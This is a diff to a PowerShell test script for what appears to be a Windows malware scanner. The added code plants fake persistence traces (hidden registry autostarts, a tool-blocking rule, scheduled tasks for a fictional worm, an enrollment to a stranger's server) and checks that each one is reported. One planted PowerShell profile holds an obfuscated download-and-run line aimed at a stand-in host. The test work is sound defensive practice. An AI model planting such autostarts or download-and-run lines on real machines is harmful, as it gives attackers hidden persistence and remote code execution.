@@ -96,6 +96,33 @@ $bait = "$env:USERPROFILE\Downloads\Invitation_Card.pdf.exe"; New-Item -ItemType
 Set-Content -LiteralPath $bait -Stream Zone.Identifier -Value '[ZoneTransfer]', 'ZoneId=3', 'HostUrl=https://bait.example.test/card?id=1'
 & $plant 'bait download' 'Invitation_Card\.pdf\.exe: pretends to be a document' $true { Test-Path $bait }
 
+# Hidden places from which Windows starts something
+$hidden = { param($name, $key, $value, $text, $finding, $ticked, $type = 'String') & $set $key $value $text $type; & $plant $name $finding $ticked ([scriptblock]::Create("(& `$get '$key' '$value') -eq '$text'")) }
+& $hidden 'sign-in script' "$hku\Environment" 'UserInitMprLogonScript' $cmd 'Hidden start, sign-in script: mshta' $true
+& $hidden 'start when a program ends' 'HKLM:\SOFTWARE\Microsoft\Windows NT\CurrentVersion\SilentProcessExit\rmmtk.exe' 'MonitorProcess' $cmd 'Hidden start, when another program ends: mshta' $true
+& $hidden 'start with the command prompt' 'HKLM:\SOFTWARE\Microsoft\Command Processor' 'AutoRun' 'rem rmmtk' 'Hidden start, with every command prompt: rem rmmtk' $false
+& $hidden 'loaded into every program' 'HKLM:\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Windows' 'AppInit_DLLs' 'C:\Users\Public\rmmtk-none.dll' 'Hidden start, loaded into every program: C:\\Users\\Public\\rmmtk-none' $false
+& $hidden 'start with remote desktop' 'HKLM:\SYSTEM\CurrentControlSet\Control\Terminal Server\Wds\rdpwd' 'StartupPrograms' 'rdpclip,rmmtk' 'Hidden start, with every remote desktop session: rmmtk' $false
+$psProfile = "$env:USERPROFILE\Documents\WindowsPowerShell\profile.ps1"; New-Item -ItemType Directory (Split-Path $psProfile) -Force | Out-Null
+Set-Content $psProfile 'Set-Alias ll ls', ('ir' + 'm https://bait.example.test/p | ie' + 'x')
+& $plant 'PowerShell profile' 'Hidden start, whenever PowerShell starts: irm' $false { Test-Path $psProfile }
+
+$rule = 'HKLM:\SOFTWARE\Policies\Microsoft\Windows\Safer\CodeIdentifiers\0\Paths\{A0B1C2D3-0000-4000-8000-00000000BBBB}'
+& $set $rule 'ItemData' 'C:\rmmtk-none\adwcleaner.exe'
+& $plant 'rule against cleaning tools' 'Rules keep these from starting: C:\\rmmtk-none\\adwcleaner' $false { [bool](& $get $rule 'ItemData') }
+
+# What the SCKit worm leaves behind
+$wormTask = 'TrapWatch'; $wormDir = "$env:ProgramData\RelayTrap"; New-Item -ItemType Directory $wormDir -Force | Out-Null; 'x' | Set-Content "$wormDir\note.txt"
+Register-ScheduledTask -TaskName $wormTask -Action (New-ScheduledTaskAction -Execute 'cmd.exe' -Argument '/c rem') -Trigger (New-ScheduledTaskTrigger -Daily -At '03:07') | Out-Null
+& $plant 'worm: task' 'Part of the SCKit worm.*TrapWatch' $true { [bool](Get-ScheduledTask -TaskName $wormTask -ErrorAction SilentlyContinue) }
+& $set "HKLM:\$cv\Run" 'RelayTrapLiteAlert' 'cmd.exe /c rem'
+& $plant 'worm: startup entry' 'Part of the SCKit worm.*RelayTrapLiteAlert' $true { [bool](& $get "HKLM:\$cv\Run" 'RelayTrapLiteAlert') }
+& $plant 'worm: folder' 'Part of the SCKit worm.*folder C:\\ProgramData\\RelayTrap' $true { Test-Path "$wormDir\note.txt" }
+
+# Managed by a stranger's server. Only reported, but it must not explain away everything else on this list.
+$enrolled = 'HKLM:\SOFTWARE\Microsoft\Enrollments\{A0B1C2D3-0000-4000-8000-00000000AAAA}'
+& $set $enrolled 'ProviderID' 'Rmmtk'; & $set $enrolled 'UPN' 'pat@bait.example.test'; & $set $enrolled 'DiscoveryServiceFullURL' 'https://abc-api.bait.example.test/EnrollmentServer/Discovery.svc'
+
 # Pasted into the Run box, newest entry
 $mru = "$hku\$cv\Explorer\RunMRU"
 & $set $mru a "$(Get-Content (Join-Path $PSScriptRoot 'samples\clickfix-command.txt') -TotalCount 1)\1"; & $set $mru b 'notepad\1'; & $set $mru MRUList 'ab'
@@ -143,6 +170,12 @@ foreach ($n in $plants.Keys) {
     if ($f) { $ids[$n] = $f.Fix.Id }
     Check ([bool]$f -and $f.Fix.On -eq $plants[$n].Ticked) "scan: $n $(if ($f) { "[$($f.Severity)] $($f.Title) -> $($f.Fix.Text)$(if ($f.Fix.On) { ', ticked' })" } else { 'NOT FOUND' })"
 }
+$m = @($t.Result.Findings | Where-Object { $_.Category -eq 'Device management' }); $m | ForEach-Object { Write-Host "  $($_.Severity) $($_.Title) | $($_.Detail)" }
+Check ($m.Count -eq 1 -and $m[0].Severity -eq 'High' -and $m[0].Title -match 'abc-api\.bait\.example\.test \(pat@bait\.example\.test\)') 'scan: an unknown server manages this PC'
+Remove-Item $enrolled -Recurse -Force
+$worm = @($t.Result.Findings | Where-Object { $_.Category -eq 'Known attack' -and $_.Title -like 'Traces of*' })
+Check ($worm.Count -eq 1 -and $worm[0].Title -match 'SCKit.*are on this PC' -and $worm[0].Detail -match 'Do not clean this PC through a ScreenConnect session') "scan: names the attack and says what to look out for ($($worm[0].Title))"
+Check (@($t.Result.Findings | Where-Object { $_.Title -match 'TrapWatch|RelayTrapLiteAlert' }).Count -eq 2) 'scan: lists each part of the attack once'
 $typed = @($t.Result.Findings | Where-Object { $_.Category -eq 'Typed command' })
 Check ($typed.Count -eq 1 -and $typed[0].Severity -eq 'High' -and $typed[0].Title -match 'Run box \d{4}-') "scan: pasted command found, with its time ($(@($typed | ForEach-Object { $_.Title }) -join ' / '))"
 Check (@($t.Result.Findings | Where-Object { $_.Title -match 'ads\.tracker' }).Count -eq 0 -and @($t.Result.Findings | Where-Object { $_.Title -match 'hosts file blocks 1 other site' }).Count -eq 1) 'scan: ad blocker lines are only mentioned'
